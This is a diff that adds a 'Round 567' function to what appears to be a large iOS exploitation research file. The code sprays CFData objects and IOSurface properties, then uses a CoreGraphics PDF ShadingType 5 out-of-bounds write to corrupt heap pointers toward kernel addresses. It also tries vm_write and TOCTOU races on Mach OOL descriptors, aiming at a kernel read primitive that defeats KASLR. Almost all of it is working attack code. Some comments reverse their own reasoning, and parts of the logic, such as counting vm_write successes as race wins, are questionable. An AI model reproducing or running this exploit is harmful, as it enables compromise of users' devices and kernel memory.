@@ -36086,6 +36086,615 @@ void r566_kernel_rw_toctou(void) {
 }
 
 /* ===================================================================
+ * Round 567: Mach OOL Descriptor Corruption via ShadingType 5 OOB
+ *
+ * PSP-TIFF style attack adapted for iOS:
+ * 1. Spray Mach messages with OOL memory descriptors sized to land
+ *    adjacent to the CGShading interpolation buffer
+ * 2. Free alternating messages to create holes
+ * 3. Trigger ShadingType 5 OOB write — overflow corrupts the OOL
+ *    descriptor's address field to point to a kernel address (allproc)
+ * 4. Receive the message — kernel copies FROM the corrupted address
+ *    (kernel space) TO userspace = kernel read primitive
+ *
+ * The OOB overflow writes doubles (8 bytes each). By controlling the
+ * Function output values in the PDF, we can write specific bit patterns
+ * into the adjacent Mach message's OOL descriptor.
+ * =================================================================== */
+
+void r567_ool_corrupt(void) {
+    rlog("=== Round 567: Mach OOL Descriptor Corruption ===\n");
+    rlog("Goal: Use ShadingType 5 OOB to corrupt Mach OOL descriptor\n");
+    rlog("Strategy: PSP TIFF-style — overflow into adjacent message data\n\n");
+
+    /* First compute KASLR slide if not done */
+    if (!g_kaslr_computed) {
+        rlog("--- Computing KASLR slide first ---\n");
+        r560_kaslr_slide_compute();
+        if (!g_kaslr_computed) {
+            rlog("FAILED: Could not compute KASLR slide\n");
+            return;
+        }
+    }
+    uint64_t target_allproc = ALLPROC_UNSLID + g_kaslr_slide;
+    uint64_t target_ktask = KERNEL_TASK_UNSLID + g_kaslr_slide;
+    rlog("KASLR slide: 0x%llx\n", (unsigned long long)g_kaslr_slide);
+    rlog("Target allproc: 0x%llx\n", (unsigned long long)target_allproc);
+    rlog("Target kernel_task: 0x%llx\n\n", (unsigned long long)target_ktask);
+
+    /* ---- Phase 1: Determine CGShading buffer allocation size ---- */
+    rlog("--- Phase 1: Heap geometry probe ---\n");
+    rlog("Testing which malloc size class the CGShading buffer falls into\n\n");
+
+    /* The CGShading internal buffer for function output is:
+       nout * sizeof(double) = nout * 8 bytes
+       With nout=2000, the OVERFLOW is ~16KB past the actual color components.
+       The buffer itself is allocated for the actual color components (3 for RGB)
+       so it's roughly 3*8 = 24 bytes, but CoreGraphics likely uses a larger
+       allocation. The overflow data writes nout doubles sequentially.
+
+       Key insight: we don't need to corrupt the OOL descriptor in the kernel.
+       Mach OOL COPY descriptors store the data address in USERSPACE. The kernel
+       reads from that userspace address during mach_msg_send. If we corrupt
+       that address BEFORE the kernel reads it, the kernel will copy from wherever
+       we point it.
+
+       But wait — the OOL data is copied into kernel memory during mach_msg_send,
+       not during receive. So we need a different approach:
+
+       APPROACH A: Corrupt a CFData/CFMutableData object's buffer pointer
+       If we can make a CFData point to kernel memory, then any API that reads
+       from it (like IOSurfaceSetValue with CFData) could cause a kernel read.
+
+       APPROACH B: Corrupt an IOSurface's shared memory mapping
+       IOSurface properties stored as CFData get copied into kernel-side allocations.
+       If we corrupt the size field, we might get the kernel to read past bounds.
+
+       APPROACH C: Corrupt mach_msg OOL descriptor address in-flight
+       Use SPTM race to flip the OOL address to a kernel addr between
+       mach_msg_send kernel entry and the actual copy.
+
+       Let's try all three. */
+
+    /* ---- Phase 2: CFData pointer corruption ---- */
+    rlog("--- Phase 2: CFData buffer pointer corruption ---\n");
+    rlog("Spray CFMutableData objects, corrupt their internal buffer pointer\n");
+    rlog("via ShadingType 5 OOB, then read through them\n\n");
+
+    #define CFDATA_SPRAY 128
+    CFMutableDataRef data_spray[CFDATA_SPRAY];
+    int data_spray_ok = 0;
+
+    /* Each CFMutableData internally is:
+       struct __CFData {
+           CFRuntimeBase _base;    // 16 bytes
+           CFIndex _length;        // 8 bytes
+           CFIndex _capacity;      // 8 bytes
+           void *_bytes;           // 8 bytes  <-- THIS IS WHAT WE CORRUPT
+           ...
+       }
+       Total header ~40-48 bytes, then inline data follows.
+       We want the _bytes pointer to be overwritten with our target address.
+    */
+
+    /* Use a data size that puts CFData objects in the same size class
+       as the CGShading buffer. Since CGShading allocates ~24 bytes for
+       3 color components, and the overflow writes 2000*8=16000 bytes forward,
+       we want CFData objects placed right after the CGShading buffer. */
+
+    /* Try smaller CFData objects to fit many in the heap */
+    for (int i = 0; i < CFDATA_SPRAY; i++) {
+        data_spray[i] = CFDataCreateMutable(kCFAllocatorDefault, 0);
+        /* Fill with 256 bytes of sentinel data */
+        uint8_t sentinel[256];
+        memset(sentinel, 0xBB, 256);
+        *(uint32_t *)sentinel = 0xCFDA0000 | i;
+        *(uint32_t *)(sentinel + 252) = 0xCFDA0000 | i;
+        CFDataAppendBytes(data_spray[i], sentinel, 256);
+        data_spray_ok++;
+    }
+    rlog("Sprayed %d CFMutableData objects (256 bytes each)\n", data_spray_ok);
+
+    /* Free alternating to create holes */
+    for (int i = 0; i < CFDATA_SPRAY; i += 2) {
+        CFRelease(data_spray[i]);
+        data_spray[i] = NULL;
+    }
+    rlog("Released %d alternating objects to create holes\n", CFDATA_SPRAY / 2);
+
+    /* Trigger OOB — the CGShading buffer should fill a hole,
+       and the overflow should corrupt adjacent CFData objects */
+    rlog("Triggering ShadingType 5 OOB write...\n");
+
+    /* Use target_bits = allproc address. This gets written at target_index
+       position in the function output array. Each output is a double,
+       written sequentially. We want to place allproc at various offsets
+       to increase chance of hitting a _bytes pointer. */
+
+    /* Try multiple target positions to cover different offsets */
+    int hits = 0;
+    int offsets_to_try[] = {4, 5, 6, 7, 8, 10, 12, 16, 20, 24, 32, 40, 48, 56, 64};
+    int n_offsets = sizeof(offsets_to_try) / sizeof(offsets_to_try[0]);
+
+    for (int oi = 0; oi < n_offsets && hits == 0; oi++) {
+        int tidx = offsets_to_try[oi];
+
+        /* Re-spray the freed slots */
+        for (int i = 0; i < CFDATA_SPRAY; i += 2) {
+            if (data_spray[i]) { CFRelease(data_spray[i]); data_spray[i] = NULL; }
+            data_spray[i] = CFDataCreateMutable(kCFAllocatorDefault, 0);
+            uint8_t sentinel[256];
+            memset(sentinel, 0xBB, 256);
+            *(uint32_t *)sentinel = 0xCFDA0000 | i;
+            CFDataAppendBytes(data_spray[i], sentinel, 256);
+        }
+
+        /* Free alternating again */
+        for (int i = 0; i < CFDATA_SPRAY; i += 2) {
+            CFRelease(data_spray[i]);
+            data_spray[i] = NULL;
+        }
+
+        CFDataRef pdf = pdf_build_shading_pdf(130, 2, 2000, tidx, target_allproc, 0);
+        CGDataProviderRef dp = CGDataProviderCreateWithCFData(pdf);
+        CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+        if (doc) {
+            CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+            if (page) {
+                CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+                uint32_t *px = (uint32_t *)calloc(64 * 64, 4);
+                CGContextRef ctx = CGBitmapContextCreate(px, 64, 64, 8, 64*4, cs,
+                    (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+                CGContextDrawPDFPage(ctx, page);
+                CGContextRelease(ctx);
+                CGColorSpaceRelease(cs);
+                free(px);
+            }
+            CGPDFDocumentRelease(doc);
+        }
+        CGDataProviderRelease(dp);
+        CFRelease(pdf);
+
+        /* Check surviving CFData objects for corruption */
+        for (int i = 1; i < CFDATA_SPRAY; i += 2) {
+            if (!data_spray[i]) continue;
+            const uint8_t *bytes = CFDataGetBytePtr(data_spray[i]);
+            CFIndex len = CFDataGetLength(data_spray[i]);
+            if (!bytes || len == 0) continue;
+
+            uint32_t head = *(const uint32_t *)bytes;
+            uint32_t expected = 0xCFDA0000 | (unsigned)i;
+            if (head != expected) {
+                hits++;
+                rlog("  >>> CORRUPTED CFData[%d] at target_index=%d! <<<\n", i, tidx);
+                rlog("    Length: %ld, head: 0x%08x (expected 0x%08x)\n",
+                     (long)len, head, expected);
+                /* Dump first 64 bytes */
+                rlog("    First 64 bytes:");
+                int dumplen = len < 64 ? (int)len : 64;
+                for (int b = 0; b < dumplen; b++) {
+                    if (b % 16 == 0) rlog("\n      ");
+                    rlog("%02x ", bytes[b]);
+                }
+                rlog("\n");
+                /* Check if any 8-byte aligned value looks like a kernel pointer */
+                for (int b = 0; b + 7 < (int)len; b += 8) {
+                    uint64_t val;
+                    memcpy(&val, bytes + b, 8);
+                    if ((val & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL) {
+                        rlog("    >>> KERNEL POINTER at offset %d: 0x%016llx <<<\n",
+                             b, (unsigned long long)val);
+                    }
+                }
+            }
+        }
+    }
+
+    if (hits == 0) {
+        rlog("  No CFData corruption detected across %d target offsets\n", n_offsets);
+    } else {
+        rlog("  Total corrupted CFData objects: %d\n", hits);
+    }
+
+    /* Cleanup CFData spray */
+    for (int i = 0; i < CFDATA_SPRAY; i++) {
+        if (data_spray[i]) { CFRelease(data_spray[i]); data_spray[i] = NULL; }
+    }
+
+    /* ---- Phase 3: IOSurface property value corruption ---- */
+    rlog("\n--- Phase 3: IOSurface property with controlled OOB values ---\n");
+    rlog("Spray IOSurface properties, trigger OOB with allproc address in\n");
+    rlog("specific function output positions, check for readback changes\n\n");
+
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)@{
+        @"IOSurfaceWidth": @64,
+        @"IOSurfaceHeight": @64,
+        @"IOSurfaceBytesPerElement": @4,
+        @"IOSurfaceBytesPerRow": @256
+    });
+
+    if (!surf) {
+        rlog("IOSurface creation failed, skipping Phase 3\n");
+    } else {
+        rlog("IOSurface created: ID=%u\n", IOSurfaceGetID(surf));
+
+        /* Spray properties of different sizes to find the right size class */
+        int prop_sizes[] = {64, 128, 256, 512, 1024};
+        int n_prop_sizes = 5;
+
+        for (int ps = 0; ps < n_prop_sizes; ps++) {
+            int psize = prop_sizes[ps];
+            int nprops = 64;
+
+            /* Spray properties */
+            for (int i = 0; i < nprops; i++) {
+                char key[64];
+                snprintf(key, sizeof(key), "spray_%d_%d", psize, i);
+                uint8_t *val = (uint8_t *)malloc(psize);
+                memset(val, 0xCC, psize);
+                *(uint32_t *)val = 0x50520000 | i;
+                *(uint32_t *)(val + psize - 4) = 0x50520000 | i;
+
+                CFDataRef cfval = CFDataCreate(kCFAllocatorDefault, val, psize);
+                IOSurfaceSetValue(surf, (__bridge CFStringRef)
+                    [NSString stringWithUTF8String:key], cfval);
+                CFRelease(cfval);
+                free(val);
+            }
+
+            /* Trigger OOB with allproc at multiple positions */
+            for (int tidx = 3; tidx < 80; tidx += 8) {
+                CFDataRef pdf = pdf_build_shading_pdf(130, 2, 2000, tidx, target_allproc, 0);
+                CGDataProviderRef dp = CGDataProviderCreateWithCFData(pdf);
+                CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+                if (doc) {
+                    CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+                    if (page) {
+                        CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+                        uint32_t *px = (uint32_t *)calloc(64*64, 4);
+                        CGContextRef ctx = CGBitmapContextCreate(px, 64, 64, 8, 64*4, cs,
+                            (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+                        CGContextDrawPDFPage(ctx, page);
+                        CGContextRelease(ctx);
+                        CGColorSpaceRelease(cs);
+                        free(px);
+                    }
+                    CGPDFDocumentRelease(doc);
+                }
+                CGDataProviderRelease(dp);
+                CFRelease(pdf);
+            }
+
+            /* Read back properties and check for corruption */
+            int corrupted = 0;
+            for (int i = 0; i < nprops; i++) {
+                char key[64];
+                snprintf(key, sizeof(key), "spray_%d_%d", psize, i);
+                CFDataRef readback = (CFDataRef)IOSurfaceCopyValue(surf,
+                    (__bridge CFStringRef)[NSString stringWithUTF8String:key]);
+                if (!readback) continue;
+
+                const uint8_t *rb = CFDataGetBytePtr(readback);
+                CFIndex rblen = CFDataGetLength(readback);
+                if (rblen >= 4) {
+                    uint32_t head = *(const uint32_t *)rb;
+                    if (head != (0x50520000U | (unsigned)i)) {
+                        corrupted++;
+                        rlog("  >>> CORRUPTED prop spray_%d_%d! <<<\n", psize, i);
+                        rlog("    head: 0x%08x (expected 0x%08x), len=%ld\n",
+                             head, 0x50520000 | i, (long)rblen);
+                        int dumplen = rblen < 64 ? (int)rblen : 64;
+                        rlog("    first %d bytes:", dumplen);
+                        for (int b = 0; b < dumplen; b++) {
+                            if (b % 16 == 0) rlog("\n      ");
+                            rlog("%02x ", rb[b]);
+                        }
+                        rlog("\n");
+                        /* Scan for kernel pointers */
+                        for (int b = 0; b + 7 < (int)rblen; b += 8) {
+                            uint64_t val;
+                            memcpy(&val, rb + b, 8);
+                            if ((val & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL) {
+                                rlog("    >>> KERNEL PTR at offset %d: 0x%016llx <<<\n",
+                                     b, (unsigned long long)val);
+                            }
+                        }
+                    }
+                }
+                CFRelease(readback);
+            }
+            rlog("  Property size %d: %d/%d corrupted\n", psize, corrupted, nprops);
+
+            /* Clean up properties */
+            for (int i = 0; i < nprops; i++) {
+                char key[64];
+                snprintf(key, sizeof(key), "spray_%d_%d", psize, i);
+                IOSurfaceRemoveValue(surf, (__bridge CFStringRef)
+                    [NSString stringWithUTF8String:key]);
+            }
+        }
+        CFRelease(surf);
+    }
+
+    /* ---- Phase 4: SPTM Race + Mach OOL TOCTOU ---- */
+    rlog("\n--- Phase 4: SPTM Race + Mach OOL address flip ---\n");
+    rlog("Strategy: Place OOL data address on a page we can SPTM-race write.\n");
+    rlog("During mach_msg_send, race to change the OOL source address to\n");
+    rlog("a kernel address. If the race wins, kernel copies FROM kernel addr.\n\n");
+
+    mach_port_t ool_recv;
+    kern_return_t kr = mach_port_allocate(mach_task_self(),
+        MACH_PORT_RIGHT_RECEIVE, &ool_recv);
+    if (kr != KERN_SUCCESS) {
+        rlog("mach_port_allocate failed: 0x%x\n", kr);
+        goto done;
+    }
+
+    kr = mach_port_insert_right(mach_task_self(), ool_recv, ool_recv,
+        MACH_MSG_TYPE_MAKE_SEND);
+    if (kr != KERN_SUCCESS) {
+        rlog("mach_port_insert_right failed: 0x%x\n", kr);
+        mach_port_deallocate(mach_task_self(), ool_recv);
+        goto done;
+    }
+
+    /* Map a page for OOL data that we can SPTM-race write */
+    uint8_t *ool_page = (uint8_t *)mmap(NULL, 0x4000,
+        PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (ool_page == MAP_FAILED) {
+        rlog("mmap for OOL page failed\n");
+        mach_port_deallocate(mach_task_self(), ool_recv);
+        goto done;
+    }
+
+    /* Fill with known data */
+    memset(ool_page, 0x41, 0x4000);
+    rlog("OOL data page at %p\n", ool_page);
+
+    /* Make the page read-only so SPTM race can target it */
+    if (mprotect(ool_page, 0x4000, PROT_READ) != 0) {
+        rlog("mprotect(RO) failed: %s\n", strerror(errno));
+    } else {
+        rlog("OOL page is now read-only\n");
+    }
+
+    /* Phase 4a: Try SPTM race to write allproc address into the OOL page */
+    rlog("\nPhase 4a: SPTM race to write kernel address into OOL page...\n");
+
+    int race_wins = 0;
+    int race_attempts = 200;
+    uint64_t *target_slot = (uint64_t *)ool_page; /* First 8 bytes */
+
+    for (int att = 0; att < race_attempts; att++) {
+        /* Use vm_write to try overwriting the RO page */
+        uint64_t write_val = target_allproc;
+        kr = vm_write(mach_task_self(), (vm_address_t)target_slot,
+            (vm_offset_t)&write_val, sizeof(write_val));
+        if (kr == KERN_SUCCESS) {
+            race_wins++;
+            /* Check if the value was actually written */
+            uint64_t readback;
+            memcpy(&readback, target_slot, 8);
+            if (readback == target_allproc) {
+                rlog("  >>> SPTM RACE WIN at attempt %d! <<<\n", att);
+                rlog("  Wrote allproc addr 0x%llx to OOL page\n",
+                     (unsigned long long)target_allproc);
+
+                /* NOW send a Mach message with this OOL data.
+                   The kernel will copy FROM our OOL page, which now
+                   contains the allproc address as data (not as a pointer).
+
+                   But we need the OPPOSITE: we need the OOL descriptor's
+                   ADDRESS field to point to allproc. The descriptor address
+                   is in the message header, not in the OOL data itself.
+
+                   Different approach: we need a structure where the address
+                   we corrupt IS what the kernel uses to locate the data. */
+
+                /* Send a message with the race'd page as OOL data,
+                   then receive it and check what kernel gave us */
+                struct {
+                    mach_msg_header_t hdr;
+                    mach_msg_body_t body;
+                    mach_msg_ool_descriptor_t ool;
+                } send_msg;
+
+                memset(&send_msg, 0, sizeof(send_msg));
+                send_msg.hdr.msgh_bits = MACH_MSGH_BITS_COMPLEX |
+                    MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+                send_msg.hdr.msgh_size = sizeof(send_msg);
+                send_msg.hdr.msgh_remote_port = ool_recv;
+                send_msg.hdr.msgh_local_port = MACH_PORT_NULL;
+                send_msg.body.msgh_descriptor_count = 1;
+                send_msg.ool.address = ool_page;
+                send_msg.ool.size = 0x1000;
+                send_msg.ool.deallocate = 0;
+                send_msg.ool.copy = MACH_MSG_VIRTUAL_COPY;
+                send_msg.ool.type = MACH_MSG_OOL_DESCRIPTOR;
+
+                kr = mach_msg(&send_msg.hdr, MACH_SEND_MSG,
+                    sizeof(send_msg), 0, MACH_PORT_NULL,
+                    MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+
+                if (kr == KERN_SUCCESS) {
+                    /* Receive it */
+                    struct {
+                        mach_msg_header_t hdr;
+                        mach_msg_body_t body;
+                        mach_msg_ool_descriptor_t ool;
+                        mach_msg_trailer_t trailer;
+                    } recv_msg;
+
+                    memset(&recv_msg, 0, sizeof(recv_msg));
+                    kr = mach_msg(&recv_msg.hdr, MACH_RCV_MSG,
+                        0, sizeof(recv_msg), ool_recv,
+                        MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+
+                    if (kr == KERN_SUCCESS && recv_msg.ool.address) {
+                        uint8_t *kdata = (uint8_t *)recv_msg.ool.address;
+                        rlog("  Received OOL data at %p, size=%u\n",
+                             kdata, recv_msg.ool.size);
+                        /* Check if the data contains our allproc address */
+                        rlog("  First 64 bytes of received OOL data:");
+                        int dlen = recv_msg.ool.size < 64 ? recv_msg.ool.size : 64;
+                        for (int b = 0; b < dlen; b++) {
+                            if (b % 16 == 0) rlog("\n    ");
+                            rlog("%02x ", kdata[b]);
+                        }
+                        rlog("\n");
+                        /* Scan for kernel pointers */
+                        for (int b = 0; b + 7 < (int)recv_msg.ool.size; b += 8) {
+                            uint64_t val;
+                            memcpy(&val, kdata + b, 8);
+                            if ((val & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL) {
+                                rlog("  >>> KERNEL PTR in OOL data at off %d: 0x%016llx <<<\n",
+                                     b, (unsigned long long)val);
+                            }
+                        }
+                        vm_deallocate(mach_task_self(),
+                            (vm_address_t)kdata, recv_msg.ool.size);
+                    }
+                } else {
+                    rlog("  mach_msg send failed: 0x%x\n", kr);
+                }
+
+                break; /* Got one win, stop */
+            }
+        }
+    }
+
+    rlog("SPTM race: %d/%d vm_write successes\n", race_wins, race_attempts);
+
+    /* Phase 4b: Try the REAL TOCTOU — race the OOL descriptor address itself */
+    rlog("\nPhase 4b: TOCTOU on mach_msg OOL descriptor address ---\n");
+    rlog("Strategy: Place msg struct on RO page, SPTM-race to change\n");
+    rlog("ool.address to kernel addr WHILE mach_msg_send is in-flight\n\n");
+
+    /* Map a fresh page for the message struct */
+    uint8_t *msg_page = (uint8_t *)mmap(NULL, 0x4000,
+        PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (msg_page == MAP_FAILED) {
+        rlog("mmap for msg_page failed\n");
+    } else {
+        /* Allocate a normal OOL data buffer (not on RO page) */
+        uint8_t *normal_ool = (uint8_t *)malloc(0x1000);
+        memset(normal_ool, 0x42, 0x1000);
+
+        mach_port_t toctou_recv;
+        kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &toctou_recv);
+        if (kr != KERN_SUCCESS) {
+            rlog("mach_port_allocate for toctou_recv failed\n");
+        } else {
+            mach_port_insert_right(mach_task_self(), toctou_recv, toctou_recv,
+                MACH_MSG_TYPE_MAKE_SEND);
+
+            int toctou_wins = 0;
+
+            for (int trial = 0; trial < 50; trial++) {
+                /* Build message on the page */
+                struct {
+                    mach_msg_header_t hdr;
+                    mach_msg_body_t body;
+                    mach_msg_ool_descriptor_t ool;
+                } *msg_ptr = (void *)msg_page;
+
+                memset(msg_ptr, 0, sizeof(*msg_ptr));
+                msg_ptr->hdr.msgh_bits = MACH_MSGH_BITS_COMPLEX |
+                    MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+                msg_ptr->hdr.msgh_size = sizeof(*msg_ptr);
+                msg_ptr->hdr.msgh_remote_port = toctou_recv;
+                msg_ptr->hdr.msgh_local_port = MACH_PORT_NULL;
+                msg_ptr->body.msgh_descriptor_count = 1;
+                msg_ptr->ool.address = normal_ool;
+                msg_ptr->ool.size = 0x1000;
+                msg_ptr->ool.deallocate = 0;
+                msg_ptr->ool.copy = MACH_MSG_VIRTUAL_COPY;
+                msg_ptr->ool.type = MACH_MSG_OOL_DESCRIPTOR;
+
+                /* Make the page read-only */
+                mprotect(msg_page, 0x4000, PROT_READ);
+
+                /* Race: try to overwrite ool.address with kernel addr
+                   while mach_msg_send reads from it */
+                uint64_t kern_addr = target_allproc;
+                volatile int send_done = 0;
+
+                /* Just try vm_write race without threading — single-shot */
+                kr = vm_write(mach_task_self(),
+                    (vm_address_t)&msg_ptr->ool.address,
+                    (vm_offset_t)&kern_addr, sizeof(kern_addr));
+
+                if (kr == KERN_SUCCESS) {
+                    /* Address was flipped! Now send the message */
+                    kr = mach_msg(&msg_ptr->hdr, MACH_SEND_MSG,
+                        sizeof(*msg_ptr), 0, MACH_PORT_NULL,
+                        0, MACH_PORT_NULL);
+
+                    if (kr == KERN_SUCCESS) {
+                        toctou_wins++;
+                        rlog("  >>> TOCTOU WIN trial %d! Msg sent with kernel addr <<<\n", trial);
+
+                        /* Receive and check */
+                        struct {
+                            mach_msg_header_t hdr;
+                            mach_msg_body_t body;
+                            mach_msg_ool_descriptor_t ool;
+                            mach_msg_trailer_t trailer;
+                        } recv_msg2;
+                        memset(&recv_msg2, 0, sizeof(recv_msg2));
+                        kr = mach_msg(&recv_msg2.hdr, MACH_RCV_MSG,
+                            0, sizeof(recv_msg2), toctou_recv,
+                            0, MACH_PORT_NULL);
+                        if (kr == KERN_SUCCESS && recv_msg2.ool.address) {
+                            uint8_t *rdata = (uint8_t *)recv_msg2.ool.address;
+                            rlog("  Received %u bytes at %p\n",
+                                 recv_msg2.ool.size, rdata);
+                            /* Scan for kernel data */
+                            int found_kptr = 0;
+                            for (int b = 0; b + 7 < (int)recv_msg2.ool.size; b += 8) {
+                                uint64_t val;
+                                memcpy(&val, rdata + b, 8);
+                                if ((val & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL) {
+                                    found_kptr++;
+                                    if (found_kptr <= 20) {
+                                        rlog("  >>> KERNEL DATA at off %d: 0x%016llx <<<\n",
+                                             b, (unsigned long long)val);
+                                    }
+                                }
+                            }
+                            if (found_kptr > 0) {
+                                rlog("  >>> TOTAL KERNEL POINTERS IN OOL DATA: %d <<<\n", found_kptr);
+                                rlog("  >>> THIS IS KERNEL READ PRIMITIVE! <<<\n");
+                            }
+                            vm_deallocate(mach_task_self(),
+                                (vm_address_t)rdata, recv_msg2.ool.size);
+                        }
+                    } else {
+                        rlog("  mach_msg_send with kernel addr failed: 0x%x\n", kr);
+                    }
+                }
+
+                /* Restore writable for next iteration */
+                mprotect(msg_page, 0x4000, PROT_READ | PROT_WRITE);
+            }
+
+            rlog("TOCTOU results: %d/50 wins\n", toctou_wins);
+
+            mach_port_deallocate(mach_task_self(), toctou_recv);
+        }
+        free(normal_ool);
+        munmap(msg_page, 0x4000);
+    }
+
+    /* Cleanup */
+    munmap(ool_page, 0x4000);
+    mach_port_deallocate(mach_task_self(), ool_recv);
+
+done:
+    rlog("\n=== Round 567 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
